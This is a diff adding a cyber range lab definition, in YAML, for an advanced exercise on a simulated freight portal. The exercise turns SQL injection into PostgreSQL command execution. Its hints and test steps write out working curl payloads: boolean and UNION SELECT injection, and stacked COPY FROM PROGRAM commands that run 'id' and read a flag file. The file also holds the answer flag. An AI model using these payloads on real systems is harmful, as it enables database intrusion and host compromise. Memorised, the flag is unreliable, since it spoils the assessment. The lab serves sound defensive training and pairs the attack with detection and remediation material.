@@ -1,0 +1,203 @@
+title: "Tracking Portal SQL Injection to Database RCE"
+category: web
+difficulty: advanced
+estimated_time: 75
+prerequisites:
+  - web-3-2-sql-injection-to-shell
+# By completion students will be able to:
+learning_outcomes:
+  - Confirm boolean-based SQL injection in a tracking page query parameter
+  - Extract database version, current user, and database name with UNION SELECT
+  - Execute an operating-system command on the database host through COPY FROM PROGRAM
+  - Retrieve command output through a scratch table and recover the assessment token
+  - Recommend parameterized queries, least-privilege database roles, and detection rules for SQL injection and COPY FROM PROGRAM
+mapped_skills:
+  - web_api
+  - incident_forensics
+assessment_criteria:
+  - Submit the correct flag.
+  - Pass every automated test step in the lab manifest.
+  - Write a short incident note naming the vulnerable parameter, the injection class, and the database privilege that allowed command execution.
+  - Write one detection query or rule for SQL keywords in the request path and one for COPY FROM PROGRAM activity.
+analyst_finding_required: true
+learning_concepts:
+  - SQL injection
+  - PostgreSQL COPY FROM PROGRAM
+  - database privilege
+  - command execution
+  - detection engineering
+competency_tags:
+  - web.postgres_sql_injection_to_rce
+  - web.sql_injection
+  - web.os_command_execution
+  - forensics.detection
+defensive_skills:
+  - use_parameterized_queries
+  - least_privilege_database_role
+  - monitor_unusual_request_patterns
+  - alert_on_sql_metacharacters
+  - restrict_database_egress
+  - disable_unnecessary_database_program_execution
+evidence_required:
+  - flag
+  - request_and_response
+  - command_output
+  - detection_rule
+  - interpretation
+  - report
+report_questions:
+  - Which request or response shows the SQL injection is present, and what did the page size change prove?
+  - What database privilege turned SQL injection into operating-system command execution?
+  - What does the evidence not prove about what else the attacker read or changed?
+  - Which two fixes would have prevented command execution even if the injection remained?
+  - What detection signal would you record before escalating the incident?
+mitre_attack:
+  - tactic: Initial Access
+    technique: T1190
+    technique_name: Exploit Public-Facing Application
+    detection: Alert on SQL metacharacters, UNION SELECT, stacked statements, and COPY FROM PROGRAM text in web access logs or query parameters.
+  - tactic: Execution
+    technique: T1059.004
+    technique_name: Unix Shell
+    detection: Alert when a database superuser role invokes COPY FROM PROGRAM or another external program execution capability, and monitor for unexpected database-server egress.
+  - tactic: Credential Access
+    technique: T1552
+    technique_name: Unsecured Credentials
+    detection: Correlate successful injection attempts with subsequent reads of scratch tables or unexpected queries in database query logs.
+owner: "OpenCyberRange Curriculum"
+content_version: "1.0.0"
+reviewed_at: "2026-12-23"
+review_status: "authored 2026-12-23; static validation passed; live walkthrough pending"
+description: "A freight tracking portal passes the ref parameter straight into a PostgreSQL query. Confirm the injection, read database identity, then turn it into operating-system command execution through COPY FROM PROGRAM and explain the defensive fixes."
+visibility: public
+week: 3
+flag: "OCR{sq1_c0py_pr0gr4m_rce}"
+tools:
+  - browser
+  - terminal
+  - curl
+scenario: |
+  Trailline runs a small freight tracking portal. Customers enter a consignment
+  reference and the page returns the matching row. A recent review noted that
+  the tracking page builds its SQL query by joining strings instead of using
+  parameters, and the application connects as the PostgreSQL owner account.
+
+  You are part of the incident-response team preparing a findings report for the
+  engineering team. Your job is to prove the impact: confirm the injection,
+  read the database identity, then demonstrate whether the database account can
+  run an operating-system command on the database host. Record the exact
+  requests and responses, recover the assessment token, and write the detection
+  and remediation notes the engineers will use.
+
+  This is a safe, simulated target. The database engine and shell are emulated
+  in the lab container; nothing leaves the lab network.
+troubleshooting: "Use curl --get --data-urlencode so quotes and spaces are encoded for you. The simulated PostgreSQL version is shown on the database error page when a lone quote breaks the query. If COPY returns a syntax error, check the closing quote and semicolon pattern: TX'; COPY artex_out FROM PROGRAM 'id'; --"
+defensive_takeaways: "Use parameterized queries for every database call. Do not give the application a superuser or table owner role; create a low-privilege role and revoke unnecessary server capabilities such as pg_execute_server_program. Put the database on a segment that cannot reach management services or the internet, and alert on SQL metacharacters, stacked statements, UNION SELECT, and COPY FROM PROGRAM text in web and database logs."
+difficulty_evidence: "Static walkthrough of the simulated tracking page, SQL evaluator, and test steps against the lab definition; live harness walkthrough not recorded; declared difficulty 'advanced' retained as provisional."
+difficulty_evidence_source: validator_and_static_walkthrough
+difficulty_evidence_sample: 1
+difficulty_evidence_quality: provisional
+difficulty_evidence_reviewed_at: "2026-12-23"
+workbook: "wiki/range/webpt/CH_WEB03_Advanced_Exploitation/04_Postgres_Injection_To_RCE/"
+
+hostnames:
+  - ip_offset: "20"
+    hostname: "trailline-tracking.lab"
+    description: "Trailline freight tracking portal (HTTP 8080)"
+
+topology:
+  nodes:
+    - id: "webapp"
+      label: "Trailline tracking portal and database host"
+      type: "server"
+      ip_offset: "20"
+      ports: [8080]
+      services: ["http"]
+      x: 1
+      y: 1
+
+hints:
+  - text: |
+      Open http://trailline-tracking.lab:8080 and track TX88000013. Then add a
+      single quote to the ref value and compare the response with a valid
+      request. A database error page is a strong signal.
+    unlock_after_minutes: 8
+
+  - text: |
+      Try a boolean expression that is always true, for example:
+
+      curl -s --get --data-urlencode "ref=TX88000013' OR 1=1--" \
+        http://trailline-tracking.lab:8080/track
+
+      The result page grows from one ticket to the whole table.
+    unlock_after_minutes: 15
+
+  - text: |
+      The query returns four columns. Use a UNION SELECT to place database
+      information in those columns:
+
+      curl -s --get \
+        --data-urlencode "ref=' UNION SELECT version(),current_user,current_database(),NULL--" \
+        http://trailline-tracking.lab:8080/track
+    unlock_after_minutes: 25
+
+  - text: |
+      The database account is a PostgreSQL superuser. Stack a COPY from a
+      program to run a command on the database host, then read the scratch
+      table back with UNION SELECT. Read /var/lib/postgresql/flag.txt on the
+      database host to recover the assessment token.
+    unlock_after_minutes: 40
+
+test:
+  steps:
+    - name: "Tracking portal health endpoint responds"
+      command: "curl -s -o /dev/null -w '%{http_code}' http://{target.webapp}:8080/health"
+      expect: "200"
+      timeout: 20
+
+    - name: "A normal tracking request returns the example ticket"
+      command: "curl -s --get --data-urlencode 'ref=TX88000013' http://{target.webapp}:8080/track | grep -o 'TX88000013' | head -n 1"
+      expect: "TX88000013"
+      timeout: 20
+
+    - name: "Boolean injection returns the full ticket table"
+      command: >-
+        curl -s --get --data-urlencode "ref=TX88000013' OR 1=1--"
+        http://{target.webapp}:8080/track | grep -o '120 tickets'
+      expect: "120 tickets"
+      timeout: 20
+
+    - name: "UNION SELECT reveals database identity"
+      command: >-
+        curl -s --get --data-urlencode "ref=' UNION SELECT version(),current_user,current_database(),NULL--"
+        http://{target.webapp}:8080/track | grep -o 'PostgreSQL 16'
+      expect: "PostgreSQL 16"
+      timeout: 20
+
+    - name: "COPY FROM PROGRAM runs a command on the database host"
+      command: >-
+        curl -s --get --data-urlencode "ref=TX'; COPY artex_out FROM PROGRAM 'id'; --"
+        http://{target.webapp}:8080/track | grep -o 'COPY 1'
+      expect: "COPY 1"
+      timeout: 20
+
+    - name: "Command output is read back through the scratch table"
+      command: >-
+        curl -s --get --data-urlencode "ref=' UNION SELECT out,NULL,NULL,NULL FROM artex_out--"
+        http://{target.webapp}:8080/track | grep -o 'uid=114(postgres)'
+      expect: "uid=114(postgres)"
+      timeout: 20
+
+    - name: "The access log records the COPY FROM PROGRAM attempt"
+      command: "curl -s http://{target.webapp}:8080/logs | grep -c 'COPY artex_out FROM PROGRAM'"
+      expect: "1"
+      timeout: 20
+
+    - name: "The database-host flag is recovered through COPY FROM PROGRAM"
+      command: >-
+        curl -s --get --data-urlencode "ref=TX'; COPY artex_out FROM PROGRAM 'cat /var/lib/postgresql/flag.txt'; --"
+        http://{target.webapp}:8080/track >/dev/null &&
+        curl -s --get --data-urlencode "ref=' UNION SELECT out,NULL,NULL,NULL FROM artex_out--"
+        http://{target.webapp}:8080/track | grep -o 'OCR{[^}]*}'
+      expect: "OCR{sq1_c0py_pr0gr4m_rce}"
+      timeout: 20
